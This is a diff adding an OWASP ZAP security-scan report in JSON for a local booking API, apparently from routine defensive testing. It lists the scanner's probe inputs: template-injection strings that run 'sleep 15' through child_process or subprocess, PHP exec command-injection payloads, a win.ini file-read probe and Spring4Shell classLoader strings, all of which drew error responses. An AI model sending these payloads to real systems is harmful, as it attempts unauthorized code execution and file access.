+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"jBLFvDPAVRwVYgTHvKejljvFKFimFrblveMiGxiglExpFNdQGDtNeYQILtkxAltyGaKLMBuILKDdjVKPqhnaiXGNNngIZfobkElkSEASEVOZholdwXtiFywnskiytpXWUvGmgfRTQVAvHYJSCbfKJxMuWoeEDHFSsoqPpoAmXqfpNbfAwFdkstwVZiLvVQILVvxhKkjowTCSqhsSGkPNduewiOFdbVCllPHtwYFLLqUnahSbsbuusOYDKJRkBrgohXrQMmnCUDUmtSbkRMTbEwIfkbXmuiQCPZQqRcpfAbAIaAAMohFNVmpFPOMNywXFYpcvPigiUcIqZVxDjRnUNShJYvSOXaXyvMWOpRSxZlMXwFebILemITWGSHZQiZZUKItGarWnQcgcmmAdPuCwJjjqqGVjDrCebNirmWdJhAIRhnJPgGtlLnEKYQCHZuRZEbaOhDRmFDBDDUPNfKOhKYnARvCqHplSuIIGDonHPlTGFIUemFcsMekoDMjXQBT)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1615",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"response.write(775,760*896,180)\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2780",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"system-property('xsl:vendor')\/>\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "131",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"thishouldnotexistandhopefullyitwillnot\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1718",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"type %SYSTEMROOT%\\\\win.ini\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "137",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"webhook\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "308",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"www.google.com\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "295",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"www.google.com\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "315",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"www.google.com\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "301",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"www.google.com:80\/\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "321",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"www.google.com:80\/search?q=ZAP\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "703",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zApPX5sS\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1970",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj 8353*7647 zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2036",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj#set($x=8057*4680)${x}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1995",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj#{8521*7508}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1988",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj${2791*4562}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2028",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj<%=9624*3716%>zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2044",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj<p th:text=\\\"${1404*4174}\\\"><\/p>zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2001",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj{#7983*8169}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1980",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj{6740*7753}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2008",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj{@1698*6760}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2049",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj{@math key=\\\"3844\\\" method=\\\"multiply\\\" operand=\\\"9346\\\"\/}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2057",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj{{37400|add:77410}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2015",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj{{6562*9022}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2021",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj{{=6277*4953}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2060",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"zj{{print \\\"5569\\\" \\\"3558\\\"}}zj\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2212",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"{system(\\\"sleep 15\\\")}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2150",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"{{= global.process.mainModule.require('child_process').execSync('sleep 15').toString() }}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2177",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"{{\\\"\\\".__class__.__mro__[1].__subclasses__()[157].__repr__.__globals__.get(\\\"__builtins__\\\").get(\\\"__import__\\\")(\\\"subprocess\\\").check_output(\\\"sleep 15\\\")}}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2193",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"{{__import__(\\\"subprocess\\\").check_output(\\\"sleep 15\\\", shell=True)}}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "2170",
+							"uri": "http://host.docker.internal:3000/payments/webhook",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook ()(\"{{range.constructor(\\\"return eval(\\\\\\\"global.process.mainModule.require('child_process').execSync('sleep 15').toString()\\\\\\\")\\\")()}}\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "424",
+							"uri": "http://host.docker.internal:3000/payments/webhook?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "432",
+							"uri": "http://host.docker.internal:3000/payments/webhook?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "2483",
+							"uri": "http://host.docker.internal:3000/payments/webhook/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/payments\/webhook\/ ()(\"John Doe\")",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "1556",
+							"uri": "http://host.docker.internal:3000/qr",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "456",
+							"uri": "http://host.docker.internal:3000/qr?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "460",
+							"uri": "http://host.docker.internal:3000/qr?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1529",
+							"uri": "http://host.docker.internal:3000/qr/verify",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/verify ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "429",
+							"otherinfo": ""
+						},
+						{
+							"id": "10",
+							"uri": "http://host.docker.internal:3000/qr/verify",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/verify ()({token})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "84",
+							"uri": "http://host.docker.internal:3000/qr/verify",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/verify ()({token})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "429",
+							"otherinfo": ""
+						},
+						{
+							"id": "426",
+							"uri": "http://host.docker.internal:3000/qr/verify?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/verify (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "429",
+							"otherinfo": ""
+						},
+						{
+							"id": "435",
+							"uri": "http://host.docker.internal:3000/qr/verify?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/verify (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "429",
+							"otherinfo": ""
+						},
+						{
+							"id": "2485",
+							"uri": "http://host.docker.internal:3000/qr/verify/",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/verify\/ ()({token})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "429",
+							"otherinfo": ""
+						},
+						{
+							"id": "1559",
+							"uri": "http://host.docker.internal:3000/spaces",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "459",
+							"uri": "http://host.docker.internal:3000/spaces?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "463",
+							"uri": "http://host.docker.internal:3000/spaces?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "1557",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId ()(class.module.classLoader.DefaultAssertio...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "462",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "465",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "461",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId/availability?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId\/availability (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('cmd.exe \/C echo iqsbzk5y5xek...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						},
+						{
+							"id": "464",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId/availability?-d+allow_url_include%3d1+-d+auto_prepend_file%3dphp://input",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId\/availability (-d allow_url_include=1 -d auto_prepend_f...)(<?php exec('echo iqsbzk5y5xekregg7rn5',$...)",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "404",
+							"otherinfo": ""
+						}
+					],
+					"count": "408",
+					"systemic": false,
+					"solution": "",
+					"otherinfo": "",
+					"reference": "",
+					"cweid": "388",
+					"wascid": "20",
+					"sourceid": "42"
+				},
+				{
+					"pluginid": "10111",
+					"alertRef": "10111",
+					"alert": "Authentication Request Identified",
+					"name": "Authentication Request Identified",
+					"riskcode": "0",
+					"confidence": "3",
+					"riskdesc": "Informational (High)",
+					"desc": "<p>The given request has been identified as an authentication request. The 'Other Info' field contains a set of key=value lines which identify any relevant fields. If the request is in a context which has an Authentication Method set to \"Auto-Detect\" then this rule will change the authentication to match the request identified.</p>",
+					"instances":[ 
+						{
+							"id": "155",
+							"uri": "http://host.docker.internal:3000/auth/login",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/login ()({email,password})",
+							"method": "POST",
+							"param": "email",
+							"attack": "",
+							"evidence": "password",
+							"otherinfo": "userParam=email\nuserValue=zaproxy@example.com\npasswordParam=password"
+						}
+					],
+					"count": "1",
+					"systemic": false,
+					"solution": "<p>This is an informational alert rather than a vulnerability and so there is nothing to fix.</p>",
+					"otherinfo": "<p>userParam=email</p><p>userValue=zaproxy@example.com</p><p>passwordParam=password</p>",
+					"reference": "<p>https://www.zaproxy.org/docs/desktop/addons/authentication-helper/auth-req-id/</p>",
+					"cweid": "-1",
+					"wascid": "-1",
+					"sourceid": "5"
+				},
+				{
+					"pluginid": "10049",
+					"alertRef": "10049-1",
+					"alert": "Non-Storable Content",
+					"name": "Non-Storable Content",
+					"riskcode": "0",
+					"confidence": "2",
+					"riskdesc": "Informational (Medium)",
+					"desc": "<p>The response contents are not storable by caching components such as proxy servers. If the response does not contain sensitive, personal or user-specific information, it may benefit from being stored and cached, to improve performance.</p>",
+					"instances":[ 
+						{
+							"id": "194",
+							"uri": "http://host.docker.internal:3000/bookings",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "198",
+							"uri": "http://host.docker.internal:3000/spaces/spaceId/availability?date=date",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces\/spaceId\/availability (date)",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "178",
+							"uri": "http://host.docker.internal:3000/auth/login",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/login ()({email,password})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						},
+						{
+							"id": "185",
+							"uri": "http://host.docker.internal:3000/auth/register",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/register ()({email,password,name})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "400",
+							"otherinfo": ""
+						},
+						{
+							"id": "197",
+							"uri": "http://host.docker.internal:3000/bookings",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings ()({spaceId,startsAt,endsAt})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "401",
+							"otherinfo": ""
+						}
+					],
+					"count": "5",
+					"systemic": false,
+					"solution": "<p>The content may be marked as storable by ensuring that the following conditions are satisfied:</p><p>The request method must be understood by the cache and defined as being cacheable (\"GET\", \"HEAD\", and \"POST\" are currently defined as cacheable)</p><p>The response status code must be understood by the cache (one of the 1XX, 2XX, 3XX, 4XX, or 5XX response classes are generally understood)</p><p>The \"no-store\" cache directive must not appear in the request or response header fields</p><p>For caching by \"shared\" caches such as \"proxy\" caches, the \"private\" response directive must not appear in the response</p><p>For caching by \"shared\" caches such as \"proxy\" caches, the \"Authorization\" header field must not appear in the request, unless the response explicitly allows it (using one of the \"must-revalidate\", \"public\", or \"s-maxage\" Cache-Control response directives)</p><p>In addition to the conditions above, at least one of the following conditions must also be satisfied by the response:</p><p>It must contain an \"Expires\" header field</p><p>It must contain a \"max-age\" response directive</p><p>For \"shared\" caches such as \"proxy\" caches, it must contain a \"s-maxage\" response directive</p><p>It must contain a \"Cache Control Extension\" that allows it to be cached</p><p>It must have a status code that is defined as cacheable by default (200, 203, 204, 206, 300, 301, 404, 405, 410, 414, 501).</p>",
+					"otherinfo": "",
+					"reference": "<p>https://datatracker.ietf.org/doc/html/rfc7234</p><p>https://datatracker.ietf.org/doc/html/rfc7231</p><p>https://www.w3.org/Protocols/rfc2616/rfc2616-sec13.html</p>",
+					"cweid": "524",
+					"wascid": "13",
+					"sourceid": "15"
+				},
+				{
+					"pluginid": "10112",
+					"alertRef": "10112",
+					"alert": "Session Management Response Identified",
+					"name": "Session Management Response Identified",
+					"riskcode": "0",
+					"confidence": "2",
+					"riskdesc": "Informational (Medium)",
+					"desc": "<p>The given response has been identified as containing a session management token. The 'Other Info' field contains a set of header tokens that can be used in the Header Based Session Management Method. If the request is in a context which has a Session Management Method set to \"Auto-Detect\" then this rule will change the session management to use the tokens identified.</p>",
+					"instances":[ 
+						{
+							"id": "156",
+							"uri": "http://host.docker.internal:3000/auth/csrf",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/csrf",
+							"method": "GET",
+							"param": "cowork_csrf",
+							"attack": "",
+							"evidence": "cowork_csrf",
+							"otherinfo": "cookie:cowork_csrf"
+						}
+					],
+					"count": "1",
+					"systemic": false,
+					"solution": "<p>This is an informational alert rather than a vulnerability and so there is nothing to fix.</p>",
+					"otherinfo": "<p>cookie:cowork_csrf</p>",
+					"reference": "<p>https://www.zaproxy.org/docs/desktop/addons/authentication-helper/session-mgmt-id/</p>",
+					"cweid": "-1",
+					"wascid": "-1",
+					"sourceid": "6"
+				},
+				{
+					"pluginid": "10049",
+					"alertRef": "10049-3",
+					"alert": "Storable and Cacheable Content",
+					"name": "Storable and Cacheable Content",
+					"riskcode": "0",
+					"confidence": "2",
+					"riskdesc": "Informational (Medium)",
+					"desc": "<p>The response contents are storable by caching components such as proxy servers, and may be retrieved directly from the cache, rather than from the origin server by the caching servers, in response to similar requests from other users. If the response data is sensitive, personal or user-specific, this may result in sensitive information being leaked. In some cases, this may even result in a user gaining complete control of the session of another user, depending on the configuration of the caching components in use in their environment. This is primarily an issue where \"shared\" caching servers such as \"proxy\" caches are configured on the local network. This configuration is typically found in corporate or educational environments, for instance.</p>",
+					"instances":[ 
+						{
+							"id": "184",
+							"uri": "http://host.docker.internal:3000/auth/me",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/me",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "",
+							"otherinfo": "In the absence of an explicitly specified caching lifetime directive in the response, a liberal lifetime heuristic of 1 year was assumed. This is permitted by rfc7234."
+						},
+						{
+							"id": "186",
+							"uri": "http://host.docker.internal:3000/health",
+							"nodeName": "http:\/\/host.docker.internal:3000\/health",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "",
+							"otherinfo": "In the absence of an explicitly specified caching lifetime directive in the response, a liberal lifetime heuristic of 1 year was assumed. This is permitted by rfc7234."
+						},
+						{
+							"id": "187",
+							"uri": "http://host.docker.internal:3000/metrics",
+							"nodeName": "http:\/\/host.docker.internal:3000\/metrics",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "",
+							"otherinfo": "In the absence of an explicitly specified caching lifetime directive in the response, a liberal lifetime heuristic of 1 year was assumed. This is permitted by rfc7234."
+						},
+						{
+							"id": "183",
+							"uri": "http://host.docker.internal:3000/spaces",
+							"nodeName": "http:\/\/host.docker.internal:3000\/spaces",
+							"method": "GET",
+							"param": "",
+							"attack": "",
+							"evidence": "",
+							"otherinfo": "In the absence of an explicitly specified caching lifetime directive in the response, a liberal lifetime heuristic of 1 year was assumed. This is permitted by rfc7234."
+						},
+						{
+							"id": "179",
+							"uri": "http://host.docker.internal:3000/auth/refresh",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/refresh ()({refreshToken})",
+							"method": "POST",
+							"param": "",
+							"attack": "",
+							"evidence": "",
+							"otherinfo": "In the absence of an explicitly specified caching lifetime directive in the response, a liberal lifetime heuristic of 1 year was assumed. This is permitted by rfc7234."
+						}
+					],
+					"count": "5",
+					"systemic": true,
+					"solution": "<p>Validate that the response does not contain sensitive, personal or user-specific information. If it does, consider the use of the following HTTP response headers, to limit, or prevent the content being stored and retrieved from the cache by another user:</p><p>Cache-Control: no-cache, no-store, must-revalidate, private</p><p>Pragma: no-cache</p><p>Expires: 0</p><p>This configuration directs both HTTP 1.0 and HTTP 1.1 compliant caching servers to not store the response, and to not retrieve the response (without validation) from the cache, in response to a similar request.</p>",
+					"otherinfo": "<p>In the absence of an explicitly specified caching lifetime directive in the response, a liberal lifetime heuristic of 1 year was assumed. This is permitted by rfc7234.</p>",
+					"reference": "<p>https://datatracker.ietf.org/doc/html/rfc7234</p><p>https://datatracker.ietf.org/doc/html/rfc7231</p><p>https://www.w3.org/Protocols/rfc2616/rfc2616-sec13.html</p>",
+					"cweid": "524",
+					"wascid": "13",
+					"sourceid": "9"
+				},
+				{
+					"pluginid": "10104",
+					"alertRef": "10104",
+					"alert": "User Agent Fuzzer",
+					"name": "User Agent Fuzzer",
+					"riskcode": "0",
+					"confidence": "2",
+					"riskdesc": "Informational (Medium)",
+					"desc": "<p>Check for differences in response based on fuzzed User Agent (eg. mobile sites, access as a Search Engine Crawler). Compares the response statuscode and the hashcode of the response body with the original response.</p>",
+					"instances":[ 
+						{
+							"id": "2876",
+							"uri": "http://host.docker.internal:3000/auth/csrf",
+							"nodeName": "http:\/\/host.docker.internal:3000\/auth\/csrf",
+							"method": "GET",
+							"param": "Header User-Agent",
+							"attack": "Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 6.1)",
+							"evidence": "",
+							"otherinfo": ""
+						},
+						{
+							"id": "2870",
+							"uri": "http://host.docker.internal:3000/bookings",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings ()({spaceId,startsAt,endsAt})",
+							"method": "POST",
+							"param": "Header User-Agent",
+							"attack": "Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 6.0)",
+							"evidence": "",
+							"otherinfo": ""
+						},
+						{
+							"id": "2854",
+							"uri": "http://host.docker.internal:3000/bookings",
+							"nodeName": "http:\/\/host.docker.internal:3000\/bookings ()({spaceId,startsAt,endsAt})",
+							"method": "POST",
+							"param": "Header User-Agent",
+							"attack": "Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 6.1)",
+							"evidence": "",
+							"otherinfo": ""
+						},
+						{
+							"id": "2869",
+							"uri": "http://host.docker.internal:3000/qr/verify",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/verify ()({token})",
+							"method": "POST",
+							"param": "Header User-Agent",
+							"attack": "Mozilla/4.0 (compatible; MSIE 7.0; Windows NT 6.0)",
+							"evidence": "",
+							"otherinfo": ""
+						},
+						{
+							"id": "2857",
+							"uri": "http://host.docker.internal:3000/qr/verify",
+							"nodeName": "http:\/\/host.docker.internal:3000\/qr\/verify ()({token})",
+							"method": "POST",
+							"param": "Header User-Agent",
+							"attack": "Mozilla/4.0 (compatible; MSIE 8.0; Windows NT 6.1)",
+							"evidence": "",
+							"otherinfo": ""
+						}
+					],
+					"count": "5",
+					"systemic": true,
+					"solution": "",
+					"otherinfo": "",
+					"reference": "<p>https://owasp.org/projects/web-security-testing-guide</p>",
+					"cweid": "0",
+					"wascid": "0",
+					"sourceid": "2946"
+				}
+			]
+		}
+	],
+	"sequences":[
+	]
+
+}
